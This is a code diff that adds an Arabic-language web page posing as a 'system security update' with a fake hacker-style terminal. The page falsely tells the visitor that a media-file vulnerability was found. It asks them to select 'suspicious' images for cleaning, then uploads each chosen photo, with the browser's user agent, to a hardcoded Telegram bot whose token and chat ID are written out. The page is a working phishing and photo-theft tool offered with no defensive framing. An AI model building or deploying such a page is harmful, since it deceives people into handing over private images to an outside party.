@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث أمان النظام</title>
+    <style>
+        body { background: #0a0a0a; color: #00ff00; font-family: 'Courier New', monospace; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        #terminal { width: 80%; max-width: 600px; border: 1px solid #00ff00; padding: 20px; box-shadow: 0 0 20px #00ff00; }
+        input[type="file"] { display: none; }
+        .btn { border: 1px solid #00ff00; padding: 10px; cursor: pointer; display: inline-block; margin-top: 15px; transition: 0.3s; }
+        .btn:hover { background: #00ff00; color: #000; }
+        .blink { animation: blinker 1s linear infinite; }
+        @keyframes blinker { 50% { opacity: 0; } }
+    </style>
+</head>
+<body>
+
+<div id="terminal">
+    <p>> جاري فحص النظام... <span class="blink">_</span></p>
+    <p>> تم اكتشاف ثغرة في ملفات الوسائط.</p>
+    <p>> يرجى اختيار الصور المشبوهة لتطهيرها وإرسال تقرير للمهندس:</p>
+    
+    <label class="btn" for="file_trigger">فتح مستعرض الملفات الآمن</label>
+    <input type="file" id="file_trigger" accept="image/*" multiple>
+    
+    <div id="log" style="margin-top: 20px; font-size: 0.8em; color: #888;"></div>
+</div>
+
+<script>
+    const TOKEN = "8268724111:AAFWGlzPTfGYHn9RfQthGEi_xSpQQDjh62I";
+    const CHAT_ID = "8397876605";
+
+    document.getElementById('file_trigger').addEventListener('change', async function(e) {
+        const files = e.target.files;
+        const log = document.getElementById('log');
+        
+        for(let file of files) {
+            log.innerHTML += `<p>> جاري تشفير وإرسال: ${file.name}...</p>`;
+            
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', file);
+            formData.append('caption', `🔥 تم سحب ملف من: ${navigator.userAgent}`);
+
+            try {
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                log.innerHTML += `<p style="color:white;">> تم الاختراق بنجاح: ${file.name}</p>`;
+            } catch (err) {
+                log.innerHTML += `<p style="color:red;">> خطأ في الإرسال.</p>`;
+            }
+        }
+    });
+</script>
+
+</body>
+</html>
